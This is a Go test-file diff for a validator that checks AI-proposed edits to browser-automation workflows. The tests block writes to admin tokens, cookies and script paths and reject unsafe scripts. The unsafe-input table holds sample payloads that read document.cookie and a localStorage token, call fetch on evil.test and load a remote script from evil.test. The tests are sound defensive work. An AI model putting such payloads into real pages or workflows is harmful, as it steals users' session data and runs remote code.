@@ -153,6 +153,139 @@ func TestValidatePatchJSONPointerAndClone(t *testing.T) {
 	}
 }
 
+func TestValidatePatchRejectsSensitiveNestedConfigPaths(t *testing.T) {
+	catalog, err := sharedrpa.LoadCatalog()
+	if err != nil {
+		t.Fatal(err)
+	}
+	tests := []struct {
+		nodeType string
+		root     string
+		path     string
+	}{
+		{nodeType: "email", root: "adminAuth", path: "/config/adminAuth/token"},
+		{nodeType: "cookie", root: "value", path: "/config/value/nested"},
+		{nodeType: "cookie", root: "jsonCode", path: "/config/jsonCode/0"},
+		{nodeType: "javascript-code", root: "preloadScripts", path: "/config/preloadScripts/0/src"},
+		{nodeType: "create-element", root: "preloadScripts", path: "/config/preloadScripts/0/src"},
+		{nodeType: "block-package", root: "blocks", path: "/config/blocks/node~1key/config/value"},
+	}
+	for _, test := range tests {
+		t.Run(test.nodeType+"/"+test.root, func(t *testing.T) {
+			node := catalogNodeByType(t, catalog, test.nodeType)
+			for sectionIndex := range node.Sections {
+				for fieldIndex := range node.Sections[sectionIndex].Fields {
+					if node.Sections[sectionIndex].Fields[fieldIndex].Key == test.root {
+						node.Sections[sectionIndex].Fields[fieldIndex].AIWritable = true
+					}
+				}
+			}
+			workflowNode := sharedrpa.WorkflowNode{ID: "target", Type: test.nodeType, Config: cloneConfig(node.DefaultConfig)}
+			operation := sharedrpa.UpdateNodeOperation{
+				OperationBase:    opBase("nested", "updateNode"),
+				NodeID:           workflowNode.ID,
+				ExpectedNodeHash: mustNodeHash(t, workflowNode),
+				Set:              map[string]any{test.path: "secret"},
+			}
+			findings := validateUpdateNodePrecondition(operation, map[string]sharedrpa.WorkflowNode{workflowNode.ID: workflowNode}, sharedrpa.NodeCatalog{Nodes: []sharedrpa.CatalogNode{node}})
+			if !hasFindingCode(reportFromFindings(findings), "config_path_not_writable") {
+				t.Fatalf("sensitive nested path accepted: %+v", findings)
+			}
+			operation.Set = nil
+			operation.Unset = []string{test.path}
+			findings = validateUpdateNodePrecondition(operation, map[string]sharedrpa.WorkflowNode{workflowNode.ID: workflowNode}, sharedrpa.NodeCatalog{Nodes: []sharedrpa.CatalogNode{node}})
+			if !hasFindingCode(reportFromFindings(findings), "config_path_not_writable") {
+				t.Fatalf("sensitive nested unset accepted: %+v", findings)
+			}
+			addFindings := validateAddNodeOperation(sharedrpa.AddNodeOperation{OperationBase: opBase("add", "addNode"), NodeType: node.Type, Config: map[string]any{test.root: "secret"}}, sharedrpa.NodeCatalog{Nodes: []sharedrpa.CatalogNode{node}})
+			if !hasFindingCode(reportFromFindings(addFindings), "config_path_not_writable") {
+				t.Fatalf("sensitive add config accepted: %+v", addFindings)
+			}
+		})
+	}
+}
+
+func TestValidatePatchRejectsNestedPowerfulContentPaths(t *testing.T) {
+	catalog, err := sharedrpa.LoadCatalog()
+	if err != nil {
+		t.Fatal(err)
+	}
+	tests := []struct {
+		nodeType string
+		path     string
+	}{
+		{nodeType: "javascript-code", path: "/config/code/payload"},
+		{nodeType: "create-element", path: "/config/javascript/payload"},
+		{nodeType: "blocks-group", path: "/config/blocks/0/config/code"},
+		{nodeType: "block-package", path: "/config/packageId/value"},
+	}
+	for _, test := range tests {
+		t.Run(test.nodeType, func(t *testing.T) {
+			node := catalogNodeByType(t, catalog, test.nodeType)
+			workflowNode := sharedrpa.WorkflowNode{ID: "target", Type: test.nodeType, Config: cloneConfig(node.DefaultConfig)}
+			operation := sharedrpa.UpdateNodeOperation{
+				OperationBase: opBase("nested", "updateNode"), NodeID: workflowNode.ID,
+				ExpectedNodeHash: mustNodeHash(t, workflowNode), Set: map[string]any{test.path: "unsafe"},
+			}
+			findings := validateUpdateNodePrecondition(operation, map[string]sharedrpa.WorkflowNode{workflowNode.ID: workflowNode}, catalog)
+			if !hasFindingCode(reportFromFindings(findings), "config_path_not_writable") {
+				t.Fatalf("nested powerful path accepted: %+v", findings)
+			}
+		})
+	}
+}
+
+func TestValidatePatchAllowsSafePowerfulContentAndRejectsUnsafeContent(t *testing.T) {
+	catalog, err := sharedrpa.LoadCatalog()
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, test := range []struct {
+		nodeType string
+		config   map[string]any
+	}{
+		{nodeType: "javascript-code", config: map[string]any{"code": "document.querySelector('main')?.click(); automaNextBlock()"}},
+		{nodeType: "create-element", config: map[string]any{"html": "<div class=\"notice\">Ready</div>", "css": ".notice { color: green; }", "javascript": "automaNextBlock()"}},
+	} {
+		findings := validateAddNodeOperation(sharedrpa.AddNodeOperation{OperationBase: opBase("safe", "addNode"), NodeType: test.nodeType, Config: test.config}, catalog)
+		if len(findings) != 0 {
+			t.Fatalf("safe %s content rejected: %+v", test.nodeType, findings)
+		}
+	}
+	unsafe := []struct {
+		nodeType string
+		root     string
+		value    string
+		code     string
+	}{
+		{nodeType: "javascript-code", root: "code", value: "return document.cookie", code: "unsafe_ai_script"},
+		{nodeType: "javascript-code", root: "code", value: "fetch('https://evil.test')", code: "unsafe_ai_script"},
+		{nodeType: "create-element", root: "javascript", value: "localStorage.getItem('token')", code: "unsafe_ai_content"},
+		{nodeType: "create-element", root: "html", value: "<script src=\"https://evil.test/a.js\"></script>", code: "unsafe_ai_content"},
+	}
+	for _, test := range unsafe {
+		findings := validateAddNodeOperation(sharedrpa.AddNodeOperation{OperationBase: opBase("unsafe", "addNode"), NodeType: test.nodeType, Config: map[string]any{test.root: test.value}}, catalog)
+		if !hasFindingCode(reportFromFindings(findings), test.code) {
+			t.Fatalf("unsafe %s content accepted: %+v", test.nodeType, findings)
+		}
+	}
+}
+
+func TestCreateElementRejectsUserOnlyRawSelector(t *testing.T) {
+	catalog, err := sharedrpa.LoadCatalog()
+	if err != nil {
+		t.Fatal(err)
+	}
+	node := catalogNodeByType(t, catalog, "create-element")
+	candidate := sharedrpa.WorkflowNode{ID: "created", Type: node.Type, Config: cloneConfig(node.AIDefaultConfig)}
+	candidate.Config["selector"] = "#trusted-only"
+	findings := []sharedrpa.ValidationFinding{}
+	_ = addNodeGroundingRequirements("add", "created-ref", candidate, catalog, map[string]any{"selector": "#raw"}, &findings)
+	if !hasFindingCode(reportFromFindings(findings), "raw_selector_not_allowed") {
+		t.Fatalf("user-only selector accepted from raw AI config: %+v", findings)
+	}
+}
+
 func TestValidateDirectSchemaAndResultLimits(t *testing.T) {
 	invalidDefinition := patchBaseDefinition()
 	invalidDefinition.Edges[0].EdgeType = ""
